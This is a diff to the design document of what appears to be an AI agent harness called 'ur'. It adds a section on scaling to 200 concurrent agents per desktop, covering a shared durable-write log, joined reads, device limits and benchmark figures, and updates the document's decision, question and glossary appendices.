+| R-MANY-4 | A device limit makes a call wait, within the call's own time, before it refuses. A refused call uses no allowance | CO-182, CO-67 |
+| R-MANY-5 | No tool's cost grows with the whole workspace or the whole history when the call touches little of either | CO-182 |
+| R-MANY-6 | Nothing becomes less durable: what is synced before a step today is synced before that step after | IC-19, DESIGN §16.7 |
+
+### 53.2 One log for durable writes
+
+```text
+log       each network has one append-only log in its local state, net/<network_id>/log/: segments of sealed
+          records under a key class of the log's own. A writer appends and waits. One sync covers everything
+          appended before it began, so waiters share it
+batch     a tool call's session entry, node state and tool_call entry go in as one append, kept or lost together
+order     a record chain's entries enter the log in seq order. An entry is signed and appended under the chain's
+          lock, and the lock is let go before the sync
+files     today's files are written from the log afterwards, unsynced. A checkpoint, past 16 MiB of log
+          (LogCheckpointByteCount) and at an orderly close, syncs each file once and then cuts the log
+restart   the log is replayed over the files, up to its last whole record, before any store answers. A torn tail is
+          dropped. A damaged record before the tail is an error, never passed over
+failed    a sync that fails takes its batches back, and every writer waiting on them is told
+before    the model call, the hook's answer or the read that waits for a write waits for the shared sync, so IC-19
+          and §16.7's write-ahead taint hold. An entry is pushed to EVS only after its sync
+growing   a store that keeps many small records in one file (EVS pins and read records, the budget ledger) appends
+          each change, not the whole file again
+reads     a read that finds the head where its pin is writes nothing. A record's last-used time is kept in memory and
+          written with the next change
+erasure   an erase, or any direct write or removal of a file the log holds, checkpoints and cuts the log first, so no
+          removed bytes stay in it
+version   while a log may stand, sidecar.json carries version 2, which an older ur refuses rather than read files
+          that lack their last writes. An orderly close puts version 1 back
+```
+
+**Who uses it.** EVS pins and read records, the budget ledger, record chains, session nodes and their state, and ingest state. **Who keeps its own sync:** bodies over 1 MiB and what a record pins, the files a log entry was ingested from, exports, vault files, restore points, run files and their taint, the capture spool, keychain files, and the budget ledger's two private formats. Js/wasm has no log: its store has no sync to share.
+
+**A limit of the format.** Damage to the last synced batch can't be told from a torn tail, so it is dropped as one.
+
+**The hook's answer** (Q-MANY-5). `ur hook` answers once the event's taint and the holds of its paths are durable, and the entry follows, in the run's order (`Ingest.HookAnswersFirst`). The answer waits for the entry where something needs it: at a session's first event and its start, at a prompt or a question to the person, in a mode that asks the person nothing, at a tool's end where the harness does not name its calls before they run, where the network's Team requires the record or its settings aren't known, and past 256 captures under way. Each PreToolUse waits for the run's entries before it, so no tool changes a file under the scan of the one before.
+
+The storage servers already commit in groups (owner decision 140). This is the same idea on the device.
+
+### 53.3 No agent waits for another's events
+
+- **Events.** Each run has its own ordered queue to the recorder, 64 entries long, and the event path only adds to it. A full queue makes that run wait, and nothing is dropped. Each agent has an emit lock of its own. A model call still waits for its own context to be synced (IC-19), and so do an answer told, a tool's start, a turn's end and the run's end.
+- **Slots.** Parked calls and jobs hold no place among the agents at work, and nor does an agent waiting for a person (§34.6).
+- **Runs.** The run store keeps an index of runs by process, its id with its start time, so finding a caller's run reads no files.
+- **Memory.** Closing a run frees its nodes, its recorder state and its session state, once its queue is written and once no run that continues it still needs them. Open views share one limit across agents (53.7).
+- **Rendering.** The path is copied under the lock and rendered outside it, under the run's own. A run keeps its last call's messages, so a call renders and hashes only what was added since. The recorded form is rendered only for a node that a redaction, a stub or a part made differ.
+- **An open run's text.** Once no call carries it, an answer's or a tool result's text of 1 KiB or more may leave memory, after this device has read the same text back from its own copy of the session and compared its hash (§24.5). A person's words, answers and system messages stay. This is off until the merged build turns the page read on (53.12).
+
+### 53.4 Do it once
+
+One helper joins identical work in flight, by key (`WorkJoin`). The first caller starts it, the rest wait, and each applies its own checks to the result. A caller that gives up doesn't cancel the work while another waits for it. Nothing is kept once it ends, unless the row says so.
+
+| Work | Key | Rule |
+|---|---|---|
+| EVS head read | repo, ref, the paths asked, the pin, the held drops, the store and identity | A fresh read never joins another: §32.4 promises it everything pushed before the call, and a read already in flight may have been answered before another device's push. A read that need not be fresh joins only one that is held to this device's own last push, so it never misses that push. Each caller verifies the head itself. No head is kept |
+| EVS file | repo, ref, path, version, commit, the entry's hash | Kept in memory once verified, and served only after the caller has read the head and path itself. **Read alone, never joined or kept:** any version with a slot, since an erase destroys the slot's key without moving the head; one a waiting DROP names; a file past the size bound; and any file of a repo that isn't a general one or is under prefix rules |
+| Push record | repo, push | Kept sealed, and opened with each use's own keys, so the signer's checks and alarms run every time. A push evs has no record of is not kept |
+| Listing | repo, ref, path, head | Every call reads the head and the directory. At a head already opened, its rows and their settings are used again |
+| git history | repo | §52.2's store holds the objects, so a second worktree downloads no blob again. Its fetch still reads and judges every push it takes. Two fetches at once are not joined |
+| Search shard tables | shard file, version | Kept in the search cache's memory, within its limit |
+| Token refresh | connection | Held tokens are numbered. Once it has the connection's slot, a call takes the newer token if there is one, and the connection is rejected only if the newest was refused. A 401 on a token minted for that same call still rejects it (§25.7) |
+| robots.txt | site | Callers already waiting get the same answer, a failure too. The next fetch asks again |
+| Page | run, URL | As §22.4: nothing crosses runs (Q-MANY-3). Fetches of one URL by one run at once are one fetch, counted once. The 32 MiB limit governs, not a count of pages |
+| Calendar file | link | Kept parsed for its 15 minutes; calls that need it at once wait for one read |
+| Mail body | message | Parsed once and kept 2 minutes, after the erasure check, which every call makes. All bodies share one device limit of 32 MiB, reads in flight counted |
+
+**How much is kept.** EVS files and push records share `EvsSettings.ReadShareByteCount`, 16 MiB on a desktop, 4 in a page Worker, 2 on a phone, and at most `ReadShareValueByteCount` each, 1 MiB, 256 KiB on a phone; 0 shares nothing. They are one client's, in memory, and go at a lock or a close. On a hosted store that memory is all there is, since the sealed disk cache is Community's alone (owner decision 816). Where a device holds the store, the disk cache is filled as well. Two processes on one device share nothing in memory.
+
+### 53.5 The workspace and `ur git`
+
+- **Byte count.** The workspace counts once when it opens, then adds and subtracts as its tools write. It counts again after a command that can write behind its back, and once an hour. The cap refuses a write only on a fresh count. The names index is kept the same way: `git` tells it which paths it changed, and it reads only those.
+- **History walks.** `status`, `push`, `merge`, `branch -d` and `commit --amend` walk the newest commit first and stop near the first commits both sides reach, as git's do. What one side alone holds is listed by commit time, with 5 more commits read past the end, as git does without a commit-graph. After a run of more than 5 commits with clocks far behind, that list can name commits the other side also has, so a push may carry commits already held. Merge bases stay exact. The store keeps git's commit-graph (§52.2).
+- **Checkout.** It trusts the index's times and sizes under git's own rule, a file changed at or after the index's time being read, so an unchanged file is not opened.
+- **Not built:** writing and hashing a checkout on several threads, and one device-wide limit on the threads and bytes of all agents' file scans. `rg`, with `grep` as its alias (§32), bounds each call by itself. `find` still walks the tree alone.
+
+### 53.6 Waiting and windows
+
+- **Check, then count.** A call checks every limit before it takes from any. Past a device's limit it waits, agents taking turns and each one's calls in order, for at most half its own timeout (Q-MANY-6). It is then refused with a time to try again that differs for each caller, and gives back what it took. A call that left and failed at its site still counts. The limits are the device's rates of fetches, searches, service calls and calendar calls, its 16 windows, and its direct sessions. The wait shows in the run (K-143).
+- **Windows kept open.** A connection, a calendar link and one run's fetches each keep one window while it is in use and for 90 s after, closed sooner if a call waits for one (Q-MANY-2). Each agent's own run has its own. Every session is still held to the addresses it may reach when it opens. Searches use a window and an exit of their own (§21.5).
+- **Search slots.** A search gives its slot up while it waits for a sync or for more of the index, and takes one again in turn.
+- **Enclave containers.** Each command's cgroup gets a CPU weight and a memory ceiling, 50% of the container's for the agents' role and 75% for the edit role, so one build can't starve the rest; the runsc runtime has neither. MCP sessions have a limit of their own, 256, apart from the 64 places of hooks and short commands.
+- **`ssh_exec`.** Not built yet. When it is, the daemon keeps one connection per enclave and user, with a channel for each call. Otherwise 50 agents on one device pass §12.4's 16 sessions.
+
+### 53.7 What 200 agents change
+
+On a desktop with 10 cores and 64 GB, on a repo of this one's size:
+
+| What | Before | Now |
+|---|---|---|
+| Git history | 340 GB: 1.7 GB of loose objects each | §52's shared store, 165 MB once by stock git's measure |
+| Checked-out files | 46 GB: 232 MB each | Copy-on-write copies where the file system has them. Elsewhere, such as ext4 and NTFS, each agent has its own, and disk space limits the writers (§35.15). An agent launched with no tool that writes reads its parent's checkout and needs none of its own (§34.8) |
+| Agents at work | 32 a run, or half the cores if that is more | 200 a run on a desktop (`AgentDesktopConcurrentCount`; Q-MANY-8). Phones, browsers and enclaves keep theirs |
+| Network windows | 16, and a model call held one for its whole stream | Model calls have their own, 200 on a desktop and 16 on a phone or in a browser (`EgressModelWindowMaxCount`). A call past them waits as 53.6's do |
+| Event logs for open views | up to 16 MiB an agent, so 3.1 GiB | One limit of 512 MiB for all agents (`DaemonViewTotalByteCount`), the oldest events dropped first. A view that had not read one is told, and reads the record (§7.6) |
+| Read records | 16,384 a network | 65,536 (`HeadReadRecordCount`), in order of use, so no read sorts |
+| A run's shared allowances | 60 fetches, 50 searches, 300 service calls and 200 mail reads for each agent | The same figures for a whole run of up to 8 agents, then an eighth more for each one past 8, at the run's highest count: at 200, 1,500 fetches and 1,250 searches, about $15 of searches, still within the run's budget and the network's daily cap. **A tainted run's limits, such as 50 service reads, don't grow**, since they limit what a hijacked run can take |
+| Fetches a device | 5 a second | Kept, with waiting (53.6). It is raised only if the bench shows agents waiting on it |
+
+The allowances were counted for each agent before, where the design had said a run, so a run of 2 to 8 agents has less than it had. A streaming window holds about 2.4 MiB of memory (53.12), so 200 at once hold about 0.6 GiB with their connections.
+
+The model provider's own rate limits stay outside the device's control. 200 agents on one account may reach them first, and §34.9's failover is the answer there.
+
+### 53.8 Alternatives considered
+
+| Alternative | Why not |
+|---|---|
+| Skip or delay the syncs | Fastest, but a power cut could lose what a model or a person already acted on. IC-19 rules it out |
+| Keep separate files and only group their syncs | Better than before, but each file still needs its own sync. The log needs one for everything |
+| SQLite in WAL mode | It groups little across writers, adds a dependency on every platform, and its pages would need sealing |
+| Cache fetched pages across runs | Faster, but one run could learn what another read, and §22.4 says no |
+| Raise the limits instead of waiting | It moves the failure to a higher number of agents |
+| Join a fresh head read with one in flight | One request fewer, but the answer could miss a push made just before the call (§32.4) |
+
+### 53.9 Decisions
+
+**D-MANY-1 (proposed; built in part).** Durable local writes go through one log per network, with shared syncs and nothing less durable (53.2). *Why:* R-MANY-1, R-MANY-6.
+
+**D-MANY-2 (proposed; built).** Identical reads in flight are done once, and each run applies its own checks (53.4). *Why:* R-MANY-2, R-MANY-3.
+
+**D-MANY-3 (proposed; built).** Device limits wait before they refuse, and a refusal uses no allowance (53.6). *Why:* R-MANY-4.
+
+**D-MANY-4 (proposed; built).** The workspace keeps a running byte count (53.5). *Why:* R-MANY-5.
+
+**D-MANY-5 (proposed; built).** `ur git` stops its history walks early, keeps a commit-graph, and trusts file times in a checkout (53.5). *Why:* R-MANY-5.
+
+**D-MANY-6 (proposed; built).** Each run has its own recorder queue, and a closed run's memory is freed (53.3). *Why:* R-MANY-1.
+
+**D-MANY-7 (decided by the owner).** One desktop is built and tested for 200 agents at work, and one run may use them all (53.7). *Why:* Q-MANY-7, Q-MANY-8; CO-183.
+
+### 53.10 Questions
+
+The owner decided Q-MANY-1, Q-MANY-7 and Q-MANY-8. The rest were built with the answer recommended here, and the owner has not confirmed them one by one (Appendix G.2).
+
+**Q-MANY-1.** Do the small fixes wait for the third pass? *Options:* (a) all wait; (b) the token check alone goes in now; (c) all six go in now. *Answer:* (a). They went first in it: the running byte count, the checkout's index time, the token check, the robots.txt failure, counting only after every limit passes, and freeing closed runs. *Decider:* owner, decided 2026-12-22 (CO-183).
+
+**Q-MANY-2.** May fetches share a window? *Options:* (a) never; (b) within one run; (c) across runs. *Answer:* (b), as built. The sites one run reads can then be linked by its exit, which its own requests often reveal anyway. (c) would link separate runs. *Decider:* owner, not yet confirmed.
+
+**Q-MANY-3.** May runs share fetched pages? *Options:* (a) no; (b) yes. *Answer:* (a), as built and as §22.4 says. Only a site's robots.txt is shared. *Decider:* owner, not yet confirmed.
+
+**Q-MANY-4.** May two identical searches in flight be paid for once? *Options:* (a) no; (b) yes. *Answer:* (a), as built. R-SRCH-8 bars answering a later query, and joining them would test that line to save about $0.012. *Decider:* owner, not yet confirmed.
+
+**Q-MANY-5.** When does a hook answer? *Options:* (a) after its entry is synced; (b) once its taint and path holds are synced, the entry following. *Answer:* (b), but (a) where the Team requires the record and in the other cases 53.2 lists. A daemon that dies between the answer and the entry loses that entry, and the run's next start counts the time it was down. *Decider:* owner, not yet confirmed; `Ingest.HookAnswersFirst` false is (a) everywhere.
+
+**Q-MANY-6.** How long may a call wait at a device limit? *Options:* (a) half its own timeout; (b) not at all; (c) its whole timeout. *Answer:* (a), as built, so 10 s for a fetch. That is long enough to absorb a burst and still leaves time to do the work. *Decider:* owner, not yet confirmed.
+
+**Q-MANY-7.** How many agents must one desktop carry? *Options:* 30 (recommended), 50 or 16. *Answer:* **"200"**. It is the test target, not a cap: CPU, memory and storage still decide how many start (§35.15). Phones keep today's numbers. *Decider:* owner, decided 2026-12-22 (CO-183).
+
+**Q-MANY-8.** May one run use all 200? *Options:* (a) yes: on a desktop the backstop of 32 a run (Q-PAR-9) becomes 200, and a run's shared allowances grow with its agents (53.7); (b) no: 200 is across runs, and each keeps the backstop of 32; (c) yes, once the person approves it for that run. *Answer:* (a). *Decider:* owner, decided 2026-12-22 (CO-183).
+
+### 53.11 Risks
+
+| Risk | Answer |
+|---|---|
+| A fault in the log loses several stores at once | Its records are sealed with a check and replayed in order. The crash tests cut the power at every step (MANY-2) |
+| A joined read gives a run something it may not see | Policy, taint and marks are applied per caller before its first byte (R-MANY-3, MANY-4) |
+| The running byte count drifts | It is recounted after commands that write by themselves, and hourly. The cap may be passed briefly, by at most one command's writes |
+| Trusted file times miss an edit | Git's own rule: a file changed at or after the index's time is read |
+| A runaway run starts 200 agents | Its budget, the depth limit of 4 and admission by capacity (§35.15) still hold it, and Stop ends the whole tree. The person sees the count while it grows |
+| Waiting hides a limit that is set too low | Waits go through §34.5's helper, so the run shows them and their cause |
+| An older `ur` opens a state with a log it can't read | `sidecar.json`'s version 2 stops it (53.2) |
+
+### 53.12 What is measured, and what waits
+
+**Before any of it,** on a shared Apple silicon Mac on 2026-12-22, with small programs that repeat the code's file operations, one tool call's durable writes took, at the median:
+
+| Agents | Three files, each synced with its directory | Shared log, three syncs in turn | Shared log, one sync |
+|---|---|---|---|
+| 1 | 32 ms | 20 ms | 5 ms |
+| 30 | 1,033 ms | 35 ms | 12 ms |
+| 200 | 7,866 ms | 60 ms | 22 ms |
+| Calls a second in all, 200 agents | 25 | 3,154 | 7,684 |
+
+**After it,** counted on Linux, so a busy machine can't change them:
+
+| What | Before | After |
+|---|---|---|
+| Syncs for one tool call, one agent | 6 | 1 |
+| Syncs for an EVS read whose head is where its pin is | 4 | 0 |
+| Bytes written for 20 budget holds, 200 held | 3,222,063 | 19,533 |
+| Syncs for 200 agents with 20 tool calls each | 24,000 | 230 that a caller waits for, and 9,153 in checkpoints that nobody waits for |
+| Requests for ten reads of one file at once | 30 | 3 |
+| Requests to list 130 files with their settings again | 4 | 1 |
+| Index tables a second search opens | 14 | 0 |
+| Objects `status` opens, one commit ahead of 10,000 | 10,005 | 11 |
+| Files `reset --hard` opens, 1 of 400 changed | 399 | 0 |
+| Directory reads for 100 edits among 70,000 files | 140,997 | 0 |
+| Rendering a call at 5,000 nodes, compacted in place | 6.0 s | 3.8 ms |
+| A window's memory, idle and with one call streaming | | 0.7 MiB and 2.4 MiB |
+
+A checkpoint still syncs each file once. So the syncs a caller waits for fell to about 1% of the old count, and all syncs to about 39%.
+
+**Not done on 2026-12-23:**
+
+- The log carries the EVS pins, the read records and the budget ledger. Record chains, session nodes, ingest state and the hook's early answer are written, and are not in the joined build: two of their crash tests failed when last run (MANY-1, MANY-2). Until they join, a tool call's three files are synced as before.
+- 53.3's queues, 53.7's counts for agents at work, model windows and views, and the freed runs are built on their own branch, not yet joined. An open run's text is not released until they meet §24.5's page read.
+- Checkouts on several threads, a device-wide limit on file scans, and joined fetches of one ref (53.4, 53.5, 53.7).
+- MANY-13, 200 scripted agents working for 10 minutes on a machine of its own, has no test yet, so R-MANY-1's 100 ms is not shown.
+- Nothing here has run on a phone, macOS or Windows, or against a real evs server.
+
+INTEGRATION.md's [MANY tests](INTEGRATION.md#many-2) hold what is built.
+
 ## Appendix A. Decision register
 
-Every D- item, 693 in all, all proposed but D-IMP-4, which the owner deferred (CO-99, item 1), D-FL-1 to D-FL-7, which the owner decided (CO-115), D-TIER-37, decided under standing acceptance (QD-2078), and D-TIER-1 to D-TIER-36, D-TIER-38 and D-TIER-39, which the owner decided (CO-118 to CO-131, CO-138 to CO-140, UI-71 to UI-73, UI-77); each stands as the design unless the owner overrides it.
+Every D- item, 706 in all, all proposed but D-JJ-1 and D-MANY-7, which the owner decided (CO-181, CO-183), D-IMP-4, which the owner deferred (CO-99, item 1), D-FL-1 to D-FL-7, which the owner decided (CO-115), D-TIER-37, decided under standing acceptance (QD-2078), and D-TIER-1 to D-TIER-36, D-TIER-38 and D-TIER-39, which the owner decided (CO-118 to CO-131, CO-138 to CO-140, UI-71 to UI-73, UI-77); each stands as the design unless the owner overrides it.
 
 | Id | § | Decision |
 |---|---|---|
@@ -22287,7 +22814,7 @@ Every D- item, 693 in all, all proposed but D-IMP-4, which the owner deferred (C
 | D-PAR-3 | §34 | `ask_person` in an attended run answers at once, and the answer arrives as a steer or a follow-up; an agent may withdraw a question it settled itself; a run no one attends keeps §33.5's rules; the bench may set a model to ask and wait. |
 | D-PAR-4 | §34 | Calls are ordered by the keys they touch, which each tool names from a call's arguments, a command that redirects, pipes into a writer or edits in place writing what it names, and keys nesting; a batch runs at once but for calls whose keys conflict; the mutation queue is per key; an R call starts as its arguments complete in the stream. |
 | D-PAR-5 | §34 | A call still running at its foreground limit, 30 s unless the bench sets another, becomes a job, its end arriving as a message; `background: true`, `job_read`, `job_wait` and `job_stop`; 8 jobs at once per agent, or its hosts' logical cores if more, behind admission by capacity, the rest queued. |
-| D-PAR-6 | §34 | A child's answer reaches its parent as a message; `agent_wait(agents, any or all, timeout?)` for a parent with nothing else to do; a launch carries what the child needs, siblings whose paths overlap told of each other; a writer child works on its own branch, merged by the parent and checked merged; a child's questions go to the person; depth 4, and a backstop of 32 agents a run, or half its hosts' logical cores if more. |
+| D-PAR-6 | §34 | A child's answer reaches its parent as a message; `agent_wait(agents, any or all, timeout?)` for a parent with nothing else to do; a launch carries what the child needs, siblings whose paths overlap told of each other; a writer child works on its own branch, merged by the parent and checked merged; a child's questions go to the person; depth 4, and a backstop of 200 agents a run on a desktop (CO-183), elsewhere 32 or half its hosts' logical cores if more. |
 | D-PAR-7 | §34 | A plan's steps name what they need and make, and a step may carry a launch; the Harness launches each step whose needs are met at once, a failed step stopping only those that need it; a program keeps its plan's graph. |
 | D-PAR-8 | §34 | Failover always on, to another instance on a refusal, and to another provider only as an alternate the person named, of the same label; with `hedge: auto`, one hedge at the p95 first-token time in attended runs and none in unattended ones; never another model; each hedge on the meter. |
 | D-PAR-9 | §34 | From 80% of the compaction trigger the summary is prepared in the background and swapped in at the trigger; a run pauses to compact only when a provider refuses a request as too large first. |
@@ -22628,10 +23155,23 @@ Every D- item, 693 in all, all proposed but D-IMP-4, which the owner deferred (C
 | D-CACHE-30 | §50 | From 2027-01-12 the Harness's one-shot calls to Gemini 4 opt out of cache writes with `cache_control={"mode":"off"}` (50.10). *(decided; CO-137)* |
 | D-CACHE-31 | §50 | The gateway passes Claude Code's `defer_loading` through to a Messages upstream; a tool loads by deferral or Messages' inline tools where offered, and on automatic caches with neither, the profile's full list from the first call where it fits, or the weak harness's `ur` tool (50.4, 50.10). *(decided; CO-137)* |
 | D-CACHE-32 | §50 | The salt stays first in every remote request; the bench measures what a shared public head before the salt would save, for a later owner decision (50.10). *(decided; CO-137)* |
+| D-JJ-1 | §52 | One packed store per repo and device, borrowed by every `ur git` worktree (52.2). *(decided; CO-181)* |
+| D-JJ-2 | §52 | Provenance is judged per worktree, never by an object's presence in the store (52.2). *(built)* |
+| D-JJ-3 | §52 | Stock jj is supported through `git-remote-ur`, with `ur jj setup` for identity and refs (52.3). *(built)* |
+| D-JJ-4 | §52 | `ur jj` waits for the bench (52.4). |
+| D-JJ-5 | §52 | The unmerged-work scan reads jj's own state and never stays silent about a repository it can't read (52.5). *(built)* |
+| D-JJ-6 | §52 | `ur git commit --amend` keeps a commit's extra headers, except signatures and a legacy encoding (52.7, 13.5). *(built)* |
+| D-MANY-1 | §53 | Durable local writes go through one log per network, with shared syncs and nothing less durable (53.2). *(built in part)* |
+| D-MANY-2 | §53 | Identical reads in flight are done once, and each run applies its own checks (53.4). *(built)* |
+| D-MANY-3 | §53 | Device limits wait before they refuse, and a refusal uses no allowance (53.6). *(built)* |
+| D-MANY-4 | §53 | The workspace keeps a running byte count (53.5). *(built)* |
+| D-MANY-5 | §53 | `ur git` stops its history walks early, keeps a commit-graph, and trusts file times in a checkout (53.5). *(built)* |
+| D-MANY-6 | §53 | Each run has its own recorder queue, and a closed run's memory is freed (53.3). *(built)* |
+| D-MANY-7 | §53 | One desktop is built and tested for 200 agents at work, and one run may use them all (53.7). *(decided; CO-183)* |
 
 ## Appendix B. Question register
 
-Every Q- item, 645 in all, each answered (CO-14). An answer stands as the design unless its decider overrides it.
+Every Q- item, 663 in all, each answered (CO-14). An answer stands as the design unless its decider overrides it.
 
 | Id | § | Question | Answer | Decider |
 |---|---|---|---|---|
@@ -22946,7 +23486,7 @@ Every Q- item, 645 in all, each answered (CO-14). An answer stands as the design
 | Q-PAR-6 | §34 | How many jobs at once per agent? | (a): 8, the rest queued and shown; an enclave's shape may raise it; since §35, a backstop behind the hosts' capacity, raised to their logical cores. | peer review |
 | Q-PAR-7 | §34 | The mentor: beside or in front? | (a): beside, when stuck and, where the bench turned step reviews on, each step, its findings as steers, within its cap; its delivery consult, its one check of the finished work, before the first pass's delivery (§35.7, §42.13, CO-96); it gates no outward action. | peer review |
 | Q-PAR-8 | §34 | What happens to parked calls when the run ends? | (a): they stay parked; an approval runs the call and resumes the run; they expire with their approval request, or after 24 hours; since §35, later work's are withdrawn at the run's deadline. | peer review |
-| Q-PAR-9 | §34 | How many agents may a run have at once? | (a): 4 levels deep; no fixed width, the budget and the providers' limits bounding it; a backstop of 32 agents a run, or half its hosts' logical cores if more, a launch past it waiting with cause `agent`. | peer review |
+| Q-PAR-9 | §34 | How many agents may a run have at once? | (a): 4 levels deep; no fixed width, the budget and the providers' limits bounding it; a backstop of 200 agents a run on a desktop (Q-MANY-8), elsewhere 32 or half its hosts' logical cores if more, a launch past it waiting with cause `agent`. | peer review; the desktop's figure, owner, decided (CO-183) |
 | Q-DUE-1 | §35 | A run with no deadline from the person or its program: what deadline? | (a), decided by the owner (CO-71): "Agent proposes (Recommended)": twice its corrected estimate, never its raw guess, capped at 4 hours in Settings › Agents, shown before the first write. | owner, decided (CO-71) |
 | Q-DUE-2 | §35 | May a later step start before the first pass is done? | (a): in a strong harness only beside it, as a job or a child with no pass-1 key, in idle capacity, preempted when pass-1 work needs it; in a weak harness in the model's own order until the first pass is past due (CO-96, §42.14). | peer review |
 | Q-DUE-3 | §35 | The first pass isn't done at the deadline: what then? | (a), decided by the owner (CO-71): "Grace for known work (Recommended)": deliver what works; a grace of 25%, Overdue, only for known work that fits it; otherwise stop; Extend and Stop offered, nothing waiting. | owner, decided (CO-71) |
@@ -23280,6 +23820,24 @@ Every Q- item, 645 in all, each answered (CO-14). An answer stands as the design
 | Q-CACHE-16 | §50 | When is it built? | (a), decided by the owner (CO-137, "Core before the merge (Recommended)"): the core cuts what every run pays from its first day, in milestones the merge builds anyway. | owner, decided (CO-137) |
 | Q-CACHE-17 | §50 | Does the public Harness head go before the salt? | (a), decided by the owner (CO-137, "Salt first; measure, decide later (Recommended)"): (b) would save about 5 points of h on short direct-path runs, but lets other customers learn by timing that some sidecar user ran a release on a model, and leaks any byte that isn't truly public. | owner, decided (CO-137) |
 | Q-CACHE-18 | §50 | Does D-TEE-8's per-run instance pin wait for the second pass? | (a), decided by the owner (CO-137, "Pin before the merge (Recommended)"): on Chutes, pinning lifted a prefix's hit rate from 43% to 100% and cut its input price 6.1 times, and a prefix outlives 10 idle minutes. | owner, decided (CO-137) |
+| Q-JJ-1 | §52 | Is jj the way to save local storage? | (a), decided by the owner (CO-181): no; fix the store, which helps git and jj alike. | owner, decided (CO-181) |
+| Q-JJ-2 | §52 | When does the store land? | (a), decided by the owner (CO-183): the third pass, first. | owner, decided (CO-183) |
+| Q-JJ-3 | §52 | Is stock jj supported officially? | (a), built: yes, the current release and the two before it, tested at each release. | owner, not yet confirmed |
+| Q-JJ-4 | §52 | Is `ur jj` built? | (a): only if the bench, which has not run, shows a gain. | owner, not yet confirmed |
+| Q-JJ-5 | §52 | Does stock jj keep snapshotting untracked files? | (a), built: yes for people; in an agents' enclave `ur jj setup` turns it off, so agents add files by name. | owner, not yet confirmed |
+| Q-JJ-6 | §52 | Do clones made by stock git or jj borrow the store too? | (a) is recommended, for those `ur mount add` makes; (b) is what is built, each a full copy. | peer review |
+| Q-JJ-7 | §52 | Does `ur git` gain `worktree add`, `list` and `remove`? | (a), built: yes, in stock git's layout. | owner, not yet confirmed |
+| Q-JJ-8 | §52 | How much history does a phone keep? | (a), built: commits and trees, file contents when first read; everything for a repo set to Keep offline. | owner, not yet confirmed |
+| Q-JJ-9 | §52 | A desktop holds a mounted repo's history twice; is one enough? | (a) for now: keep both. Measure evs's mirror first, then drop from it what the store has if it is a large share. | owner, after the measurement |
+| Q-JJ-10 | §52 | When does a store leave the device? | (a), built: 30 days after its last worktree or mount goes, a setting. | owner, not yet confirmed |
+| Q-MANY-1 | §53 | Do the small fixes wait for the third pass? | (a), decided by the owner (CO-183): all wait, and go first in it. | owner, decided (CO-183) |
+| Q-MANY-2 | §53 | May fetches share a window? | (b), built: within one run, never across runs. | owner, not yet confirmed |
+| Q-MANY-3 | §53 | May runs share fetched pages? | (a), built: no; only a site's robots.txt. | owner, not yet confirmed |
+| Q-MANY-4 | §53 | May two identical searches in flight be paid for once? | (a), built: no. | owner, not yet confirmed |
+| Q-MANY-5 | §53 | When does a hook answer? | (b): once its taint and path holds are synced, the entry following, but after the entry where the Team requires the record and in the other cases 53.2 lists. Written, not yet in the joined build. | owner, not yet confirmed |
+| Q-MANY-6 | §53 | How long may a call wait at a device limit? | (a), built: half its own timeout. | owner, not yet confirmed |
+| Q-MANY-7 | §53 | How many agents must one desktop carry? | decided by the owner (CO-183): "200". | owner, decided (CO-183) |
+| Q-MANY-8 | §53 | May one run use all 200? | (a), decided by the owner (CO-183): yes, on a desktop, and a run's shared allowances grow with its agents. | owner, decided (CO-183) |
 
 ### Implementation decisions of 2026-12-17
 
@@ -23837,6 +24395,14 @@ Every Q- item, 645 in all, each answered (CO-14). An answer stands as the design
 | Refined run | a run of a program whose owner turned refining on: a reference run and two edited copies, probed in copies of the workspace that act on nothing, a composition, then the kept run, which acts, tainted; its edits that run's alone (§31.14.1) |
 | Search record | the bench's private record of every session, candidate, probe, verdict and admission of its harness search, which later passes read (§31.14.1) |
 | Draft | in the eval suite, an edit of a person's rule or skill that a model they picked wrote from part of their repository's history, measured on the rest and offered as a pull request (§41.19, §31.14.1) |
+| Store (a repo's, on a device) | one packed copy of a repo's pushed history that every `ur git` worktree of it on the device borrows; for a mounted repo, the daemon's bare repository (§52.2) |
+| Borrow | to read a store's objects without holding a copy; the worktree keeps only its own refs, index and unpushed objects (§52.2) |
+| Admitted (an object) | one a worktree may read from the store with no new taint, since its own refs reach it or a push judged for it carries it (§52.2) |
+| Colocated | a jj repository with git beside it in one folder, which `ur mount add --jj` makes (§52.3) |
+| Network log | the append-only log each network's durable local writes go through, one sync covering every writer that waits (§53.2) |
+| Checkpoint (the network log's) | syncing the files the log covers, once each, and cutting it (§53.2). A run's checkpoint is §35.7's |
+| Joined read | one piece of work done once for every caller that asked for the same at the same moment, each caller's checks its own (§53.4) |
+| Run allowance | a run's shared count of fetches, searches, service calls and mail reads, growing past 8 agents at work (§53.7) |
 
 ## Appendix D. Amendments to DESIGN.md
 
@@ -24014,6 +24580,11 @@ For a design-records track to fold, each with the section of this document that 
 | §16.10 documents and doc tables | a vault's run cards and personal entries | also one turn document per turn, and the names partition's rows | §39.5, §39.10 (applied) |
 | §18.5 `SidecarSearchQuery` | no kind filter | `Kinds`, `turn` among them, for T9's search of what sessions said | §39.10 (applied) |
 | RECORD.md section 6.4 | `ToolCallBody` and `TranscriptBody` with no links; `DisclosureBody`'s acts 1 to 3; `ChangedPath`'s attributions 1 to 3 | `FileLink`s in both; act 4, `file`, a file the person shared or exported, with its destination's kind; attribution 4, `person` (CO-78, CO-80) | §39.8, §39.17, §39.19 (applied) |
+| §5.9 the state tree | no log | `net/<network_id>/log/`, durable writes not yet in their files (CO-182) | §53.2 (applied) |
+| §11.11 the local tier's `set by` row and upkeep | the committer settings by `ur mount add`, `ur mount share` and `git-remote-ur`; `git gc` at most daily | jj's two settings by `ur jj setup`; the bare repository is the device's store of its repo, packed and pruned by the daemon by every borrowing worktree's roots, never by `git gc` (CO-180, CO-181) | §52.2, §52.3 (applied) |
+| §16.7 "How" | the hook exits within 300 ms | and answers once its taint and path holds are durable, the entry following, but where something needs the entry (Q-MANY-5) | §53.2 (applied when the hook's early answer is joined, §53.12) |
+| §22.9 the conformance list | no jj | a jj row: the current release and the two before it (CO-180) | §52.3 (applied) |
+| DESIGN-DETAILS.md 8.2.11 the bare repository's upkeep | `git gc --prune=2.weeks.ago` | the store's own upkeep, on the same thresholds | §52.2 (applied) |
 
